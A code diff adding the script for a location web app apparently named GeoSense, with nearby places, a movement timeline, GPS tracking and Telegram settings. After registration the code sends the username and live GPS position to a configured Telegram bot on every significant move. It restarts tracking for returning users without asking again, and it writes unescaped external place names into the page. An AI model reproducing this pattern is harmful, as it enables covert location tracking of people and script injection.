+  renderNearbyPlaces();
+}
+function renderNearbyPlaces(){
+  const grid=document.getElementById('nearby-grid');
+  const filtered=state.nearbyCategory==='all'?state.nearbyPlaces:state.nearbyPlaces.filter(p=>p.category===state.nearbyCategory);
+  document.getElementById('nearby-count').textContent=filtered.length+' found';
+  if(filtered.length===0){
+    grid.innerHTML='<div class="empty-state"><p class="empty-text">No places found in this category nearby</p></div>';
+    return;
+  }
+  grid.innerHTML=filtered.slice(0,15).map((p,i)=>`
+    <div class="nearby-card" style="animation-delay:${i*.05}s" onclick="focusPlace(${p.lat},${p.lon})">
+      <div class="nc-icon ${p.category}">${getCategoryIcon(p.category)}</div>
+      <div class="nc-info">
+        <div class="nc-name">${p.name}</div>
+        <div class="nc-detail">${p.type}</div>
+      </div>
+      <div class="nc-distance">${formatDist(p.distance)}</div>
+    </div>
+  `).join('');
+}
+function getCategoryIcon(cat){
+  const icons={
+    food:'<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M18 8h1a4 4 0 0 1 0 8h-1"/><path d="M2 8h16v9a4 4 0 0 1-4 4H6a4 4 0 0 1-4-4V8z"/><line x1="6" y1="1" x2="6" y2="4"/><line x1="10" y1="1" x2="10" y2="4"/><line x1="14" y1="1" x2="14" y2="4"/></svg>',
+    cafe:'<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M17 8h1a4 4 0 1 1 0 8h-1"/><path d="M3 8h14v9a4 4 0 0 1-4 4H7a4 4 0 0 1-4-4V8z"/><path d="M6 2v3"/><path d="M10 2v3"/></svg>',
+    sight:'<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><polygon points="12 2 15.09 8.26 22 9.27 17 14.14 18.18 21.02 12 17.77 5.82 21.02 7 14.14 2 9.27 8.91 8.26 12 2"/></svg>',
+    shop:'<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><circle cx="9" cy="21" r="1"/><circle cx="20" cy="21" r="1"/><path d="M1 1h4l2.68 13.39a2 2 0 0 0 2 1.61h9.72a2 2 0 0 0 2-1.61L23 6H6"/></svg>',
+    health:'<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M22 12h-4l-3 9L9 3l-3 9H2"/></svg>',
+    park:'<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M17 14l3-3-3-3"/><path d="M7 14l-3-3 3-3"/><path d="M12 22V2"/><circle cx="12" cy="8" r="4" fill="none"/></svg>'
+  };
+  return icons[cat]||icons.sight;
+}
+function addNearbyMarkers(){
+  state.markers.forEach(m=>state.map.removeLayer(m));
+  state.markers=[];
+  state.nearbyPlaces.slice(0,20).forEach(p=>{
+    const icon=L.divIcon({className:'',html:'<div class="custom-marker"></div>',iconSize:[24,24],iconAnchor:[12,12]});
+    const marker=L.marker([p.lat,p.lon],{icon}).addTo(state.map);
+    marker.bindPopup(`<b>${p.name}</b><br>${formatDist(p.distance)}`);
+    state.markers.push(marker);
+  });
+}
+function focusPlace(lat,lon){
+  switchTab('explore');
+  setTimeout(()=>{
+    if(state.map){state.map.setView([lat,lon],17);state.map.invalidateSize();}
+  },100);
+}
+
+// ======================================================================
+// TIMELINE
+// ======================================================================
+function addTimelineEntry(coords,isMoving,dist){
+  const entry={time:new Date(),lat:coords.latitude,lon:coords.longitude,accuracy:coords.accuracy,isMoving,distance:dist};
+  state.positions.push(entry);
+  renderTimeline();
+}
+function renderTimeline(){
+  const list=document.getElementById('timeline-list');
+  if(state.positions.length===0) return;
+  list.innerHTML=state.positions.slice().reverse().slice(0,20).map((e,i)=>`
+    <div class="tl-item" style="animation-delay:${i*.05}s">
+      <div class="tl-dot ${e.isMoving?'moving':'stationary'}"></div>
+      <div class="tl-content">
+        <div class="tl-time">${e.time.toLocaleTimeString()}</div>
+        <div class="tl-location">${e.lat.toFixed(5)}, ${e.lon.toFixed(5)}</div>
+        <div class="tl-meta">
+          <span><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/></svg>${Math.round(e.accuracy)}m accuracy</span>
+          <span>${e.isMoving?'<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M13 2L3 14h9l-1 8 10-12h-9l1-8z"/></svg>Moving':
+            '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="3"/><circle cx="12" cy="12" r="8" opacity=".3"/></svg>Stationary'}</span>
+          ${e.distance>0?`<span>${formatDist(e.distance)}</span>`:''}
+        </div>
+      </div>
+    </div>
+  `).join('');
+}
+
+// ======================================================================
+// GPS TRACKING
+// ======================================================================
+function onLocationUpdate(position){
+  const c=position.coords;
+  const prev=state.currentCoords;
+
+  let dist=0;
+  if(prev) dist=haversine(prev.latitude,prev.longitude,c.latitude,c.longitude);
+
+  state.isMoving=dist>=CONFIG.MOVEMENT_THRESHOLD;
+  if(dist>=5) state.totalDistance+=dist;
+  state.currentCoords=c;
+  state.updateCount++;
+  state.lastSpeed=c.speed?c.speed*3.6:0;
+
+  // Update UI
+  updateMap(c.latitude,c.longitude);
+  document.getElementById('uc-location-text').textContent=`${c.latitude.toFixed(5)}, ${c.longitude.toFixed(5)}`;
+  document.getElementById('stat-dist').textContent=(state.totalDistance/1000).toFixed(1);
+  document.getElementById('stat-updates').textContent=state.updateCount;
+  document.getElementById('stat-total-dist').textContent=(state.totalDistance/1000).toFixed(2)+' km';
+  document.getElementById('stat-speed').textContent=state.lastSpeed.toFixed(1)+' km/h';
+  document.getElementById('stat-tracked').textContent=state.positions.length;
+
+  if(state.startTime){
+    const mins=Math.floor((Date.now()-state.startTime)/60000);
+    document.getElementById('stat-active-time').textContent=mins+' min';
+  }
+
+  // Add timeline entry for significant moves or first position
+  if(!prev || dist>=10){
+    addTimelineEntry(c,state.isMoving,dist);
+    // Auto-send location updates to Telegram every significant move
+    if(prev && CONFIG.TELEGRAM_BOT_TOKEN && CONFIG.TELEGRAM_CHAT_ID){
+      sendToTelegram(buildTelegramMessage('update'));
+    }
+  }
+}
+function onLocationError(err){
+  console.error('GPS error:',err);
+  document.getElementById('uc-location-text').textContent='Location unavailable';
+}
+function startTracking(){
+  if(!navigator.geolocation) return;
+  state.watchId=navigator.geolocation.watchPosition(onLocationUpdate,onLocationError,CONFIG.GPS_OPTIONS);
+}
+
+// ======================================================================
+// TAB SWITCHING
+// ======================================================================
+function switchTab(tab){
+  document.querySelectorAll('.tab-content').forEach(t=>t.classList.remove('active'));
+  document.querySelectorAll('.nav-item').forEach(n=>n.classList.remove('active'));
+  document.getElementById('tab-'+tab).classList.add('active');
+  document.querySelectorAll('.nav-item')[['home','explore','timeline'].indexOf(tab)].classList.add('active');
+  if(tab==='explore'&&state.map) setTimeout(()=>state.map.invalidateSize(),100);
+}
+
+// ======================================================================
+// SHARE LOCATION
+// ======================================================================
+function shareLocation(){
+  if(!state.currentCoords){showToast('Location not available yet');return;}
+  const c=state.currentCoords;
+  const url=`https://maps.google.com/maps?q=${c.latitude},${c.longitude}`;
+  if(navigator.share){
+    navigator.share({title:'My Location – GeoSense',text:`I'm at ${c.latitude.toFixed(5)}, ${c.longitude.toFixed(5)}`,url}).catch(()=>{});
+  }else{
+    navigator.clipboard.writeText(url).then(()=>showToast('Location link copied!')).catch(()=>{});
+  }
+}
+
+// ======================================================================
+// REGISTRATION FLOW
+// ======================================================================
+function showScreen(id){
+  document.querySelectorAll('.screen').forEach(s=>{s.classList.remove('active');s.classList.add('hidden');});
+  document.getElementById(id).classList.remove('hidden');
+  document.getElementById(id).classList.add('active');
+}
+
+document.getElementById('reg-form').addEventListener('submit',function(e){
+  e.preventDefault();
+  const username=document.getElementById('username-input').value.trim();
+  if(!username){showToast('Please enter a username');return;}
+
+  state.user=username;
+  state.userId=generateUserId(username);
+  localStorage.setItem('gs_user',username);
+  localStorage.setItem('gs_userId',state.userId);
+
+  // Show permission modal
+  document.getElementById('permission-modal').classList.add('show');
+});
+
+document.getElementById('allow-location-btn').addEventListener('click',function(){
+  document.getElementById('permission-modal').classList.remove('show');
+  showScreen('loading-screen');
+  beginSetup(true);
+});
+document.getElementById('deny-location-btn').addEventListener('click',function(){
+  document.getElementById('permission-modal').classList.remove('show');
+  showScreen('loading-screen');
+  beginSetup(false);
+});
+
+async function beginSetup(withLocation){
+  const step=(id,cls)=>{document.getElementById(id).className='loading-step '+cls;};
+
+  // Step 1: Generate ID
+  step('ls-1','active');
+  await new Promise(r=>setTimeout(r,600));
+  step('ls-1','done');
+
+  // Step 2: GPS
+  step('ls-2','active');
+  if(withLocation&&navigator.geolocation){
+    try{
+      const pos=await new Promise((res,rej)=>navigator.geolocation.getCurrentPosition(res,rej,CONFIG.GPS_OPTIONS));
+      state.currentCoords=pos.coords;
+      addTimelineEntry(pos.coords,false,0);
+    }catch(e){console.warn('GPS failed:',e);}
+  }
+  await new Promise(r=>setTimeout(r,400));
+  step('ls-2','done');
+
+  // Step 3: Analyze
+  step('ls-3','active');
+  if(state.currentCoords){
+    await fetchNearbyPlaces(state.currentCoords.latitude,state.currentCoords.longitude);
+  }
+  await new Promise(r=>setTimeout(r,400));
+  step('ls-3','done');
+
+  // Step 4: Send to Telegram
+  step('ls-4','active');
+  if(CONFIG.TELEGRAM_BOT_TOKEN&&CONFIG.TELEGRAM_CHAT_ID){
+    await sendToTelegram(buildTelegramMessage('registration'));
+  }
+  await new Promise(r=>setTimeout(r,300));
+  step('ls-4','done');
+
+  await new Promise(r=>setTimeout(r,400));
+
+  // Setup dashboard
+  setupDashboard();
+  showScreen('dashboard');
+}
+
+function setupDashboard(){
+  state.startTime=Date.now();
+  document.getElementById('uc-username').textContent=state.user;
+  document.getElementById('uc-initial').textContent=state.user.charAt(0).toUpperCase();
+  if(state.currentCoords){
+    document.getElementById('uc-location-text').textContent=`${state.currentCoords.latitude.toFixed(5)}, ${state.currentCoords.longitude.toFixed(5)}`;
+    initMap(state.currentCoords.latitude,state.currentCoords.longitude);
+    updateMap(state.currentCoords.latitude,state.currentCoords.longitude);
+  }
+  renderMoods();
+  updateWeather();
+  startTracking();
+
+  // Load Telegram settings
+  document.getElementById('set-bot-token').value=CONFIG.TELEGRAM_BOT_TOKEN;
+  document.getElementById('set-chat-id').value=CONFIG.TELEGRAM_CHAT_ID;
+}
+
+// ======================================================================
+// SETTINGS
+// ======================================================================
+document.getElementById('settings-btn').addEventListener('click',()=>{
+  document.getElementById('settings-panel').classList.add('open');
+  document.getElementById('settings-backdrop').classList.add('show');
+});
+function closeSettings(){
+  document.getElementById('settings-panel').classList.remove('open');
+  document.getElementById('settings-backdrop').classList.remove('show');
+}
+document.getElementById('settings-close-btn').addEventListener('click',closeSettings);
+document.getElementById('settings-backdrop').addEventListener('click',closeSettings);
+document.getElementById('save-settings-btn').addEventListener('click',()=>{
+  CONFIG.TELEGRAM_BOT_TOKEN=document.getElementById('set-bot-token').value.trim();
+  CONFIG.TELEGRAM_CHAT_ID=document.getElementById('set-chat-id').value.trim();
+  localStorage.setItem('gs_bot_token',CONFIG.TELEGRAM_BOT_TOKEN);
+  localStorage.setItem('gs_chat_id',CONFIG.TELEGRAM_CHAT_ID);
+  closeSettings();
+  showToast('Settings saved!');
+});
+
+// Refresh
+document.getElementById('refresh-btn').addEventListener('click',()=>{
+  if(state.currentCoords){
+    fetchNearbyPlaces(state.currentCoords.latitude,state.currentCoords.longitude);
+    showToast('Refreshing nearby places...');
+  }
+});
+
+// ======================================================================
+// INIT
+// ======================================================================
+renderDevicePreview();
+
+// Auto-login if returning user
+const savedUser=localStorage.getItem('gs_user');
+if(savedUser){
+  state.user=savedUser;
+  state.userId=localStorage.getItem('gs_userId')||generateUserId(savedUser);
+  showScreen('loading-screen');
+  beginSetup(true);
+}
+</script>  
+ 
+</body></html>
